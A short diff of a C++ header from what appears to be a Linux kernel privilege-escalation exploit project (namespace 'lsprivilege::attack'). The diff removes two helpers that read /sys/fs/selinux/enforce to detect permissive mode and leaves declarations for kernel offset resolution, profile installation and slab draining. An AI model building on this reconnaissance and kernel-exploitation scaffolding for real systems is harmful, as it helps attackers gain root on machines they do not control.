@@ -25,19 +25,6 @@ namespace lsprivilege::attack {
                target < lsprivilege::kernel::g_direct_map_end;
     }
 
-    inline int32_t check_selinux_off(void) {
-        lsprivilege::support::UniqueFd efd(open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC));
-        if (!efd.valid()) return 0;
-        std::array<char, 4> b{};
-        read(efd.get(), b.data(), b.size());
-        return b[0] == '0';
-    }
-
-    inline int32_t enforce_readable(void) {
-        lsprivilege::support::UniqueFd efd(open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC));
-        return efd.valid() ? 1 : 0;
-    }
-
     void resolve_profile_addresses(void);
     void install_profile(const struct lsprivilege::profile::kernel_offsets &decoded);
     void slab_drain(void);
